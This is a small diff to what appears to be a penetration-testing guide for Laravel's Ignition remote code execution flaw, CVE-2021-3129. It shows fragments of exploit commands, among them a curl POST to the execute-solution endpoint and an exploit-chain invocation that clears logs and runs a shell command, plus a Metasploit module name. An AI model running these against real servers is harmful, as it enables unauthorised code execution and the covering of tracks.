@@ -224,7 +224,7 @@ curl -sk -X POST "https://$TARGET/_ignition/execute-solution" \
 #    Full chain: python3 laravel-exploit.py https://$TARGET/ --clear-logs --shell "id"
 ```
 
-Automated: `nuclei -t http/cves/2021/CVE-2021-3129.yaml`, Metasploit `exploit/multi/php/ignition_laravel_debug_rce`.
+Automated: Metasploit `exploit/multi/php/ignition_laravel_debug_rce`; manual `_ignition/execute-solution` probe for CVE-2021-3129.
 
 ### Phase 3 — `.env` and config exposure
 
